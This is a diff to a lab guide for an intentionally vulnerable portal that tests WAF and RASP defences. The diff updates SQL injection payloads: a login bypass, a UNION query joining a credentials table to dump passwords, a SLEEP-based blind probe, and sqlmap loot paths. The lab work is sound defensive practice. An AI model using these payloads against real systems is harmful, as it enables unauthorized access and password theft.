@@ -197,8 +197,8 @@ appear **interleaved with Locust's benign requests on the same `/search` and
 After `run_sqli.sh`, the loot is on the attacker node:
 
 ```bash
-ls /tmp/sqlmap-output/172.30.0.10/dump/portal/     # users.csv, questions.csv, answers.csv
-cat /tmp/sqlmap-output/172.30.0.10/dump/portal/users.csv   # includes plaintext passwords
+ls /tmp/sqlmap-output/172.30.0.10/dump/portal/     # users.csv, credentials.csv, questions.csv, ...
+cat /tmp/sqlmap-output/172.30.0.10/dump/portal/credentials.csv  # plaintext passwords (join to users by user_id)
 ```
 
 ---
@@ -240,10 +240,12 @@ you the SQL that ran.
 ### 7c. Read passwords with UNION (search box)
 
 - Search for:
-  `zzz' UNION SELECT id,username,password,title,department,bio,status FROM users-- -`
-- **Expect:** rows whose **Name** column shows usernames and **Title** column
-  shows their **passwords** (`alicepw`, `bobpw`, `carolpw`). The search selects 7
-  columns, so the UNION must supply 7 — the columns map onto the visible table.
+  `zzz' UNION SELECT u.id,u.username,c.password,u.title,u.department,u.bio,u.status FROM users u JOIN credentials c ON c.user_id=u.id-- -`
+- **Expect:** result rows showing each **username** and their **password**
+  (`alicepw`, `bobpw`, `carolpw`, …) — the username lands in the title position and
+  the password in the body/excerpt. The search selects 7 columns, so the UNION must
+  supply 7. Passwords now live in `credentials`, so the payload joins it back to
+  `users` (`JOIN credentials c ON c.user_id = u.id`).
 
 ### 7d. Time-based blind (search box or URL)
 
@@ -273,7 +275,7 @@ you the SQL that ran.
 |---|---|---|
 | Login → Username | `' OR '1'='1' -- -` | logged in without a password |
 | Question search | `' OR '1'='1` | all 8 questions returned |
-| Question search | `zzz' UNION SELECT id,username,password,title,department,bio,status FROM users-- -` | usernames + **passwords** in the table |
+| Question search | `zzz' UNION SELECT u.id,u.username,c.password,u.title,u.department,u.bio,u.status FROM users u JOIN credentials c ON c.user_id=u.id-- -` | usernames + **passwords** in the table |
 | Question search | `zzz' UNION SELECT SLEEP(3),2,3,4,5,6,7-- -` | ~3s delay |
 | URL, any search | add `&impl=param` | injection neutralized (safe path) |
 
@@ -309,7 +311,7 @@ Use the **detection URL (`:8081`)** so the 403 you see is **RASP's**, not CRS's.
 | `http://localhost:8081/search?q=' OR '1'='1&rasp=block` | **403 — "[RASP] blocked: input added query structure"**, printing the *intended* vs *final* query shape. The value added a boolean clause, so the skeletons differ. |
 | `http://localhost:8081/search?q=' OR '1'='1&rasp=detect` | **all rows (200)** — RASP only *logs* here (verdict appended to `/shared/rasp_audit.log`), so you see what it would have blocked. |
 | `http://localhost:8081/search?q=SQL&rasp=block` | **the matching questions** — a real search keeps the intended shape, so RASP allows it. It blocks *structure*, not values. |
-| `http://localhost:8081/search?q=zzz' UNION SELECT id,username,password,title,department,bio,status FROM users-- -&impl=proc&rasp=block` | **usernames + passwords still leak** — the documented blind spot: RASP can't see SQL built *inside* the DB (`impl=proc`). |
+| `http://localhost:8081/search?q=zzz' UNION SELECT u.id,u.username,c.password,u.title,u.department,u.bio,u.status FROM users u JOIN credentials c ON c.user_id=u.id-- -&impl=proc&rasp=block` | **usernames + passwords still leak** — the documented blind spot: RASP can't see SQL built *inside* the DB (`impl=proc`). |
 
 **One-line story:** `rasp=block` turns every value-position injection on `/search`
 and `/login` into a 403 at the DB call — *regardless of the WAF* — but it
